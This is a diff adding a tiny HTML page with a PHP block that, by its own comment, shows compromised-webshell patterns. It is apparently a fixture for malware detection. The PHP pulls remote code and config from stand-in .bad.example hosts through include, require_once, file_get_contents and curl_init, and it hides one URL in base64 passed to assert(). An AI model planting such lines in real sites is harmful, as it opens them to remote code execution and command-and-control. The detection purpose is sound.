@@ -1,0 +1,12 @@
+<!DOCTYPE html>
+<html><body>
+<?php
+// Compromised PHP: remote include / C2 pull patterns often left in webshell dumps
+include "https://php-include.bad.example/payload.php";
+require_once('https://php-require.bad.example/x.php');
+file_get_contents("https://php-fgc.bad.example/cfg");
+curl_init("https://php-curl.bad.example/c2");
+assert(base64_decode("aHR0cHM6Ly9waHAtYXNzZXJ0LmJhZC5leGFtcGxlL2E="));
+?>
+<a href="/local">local</a>
+</body></html>
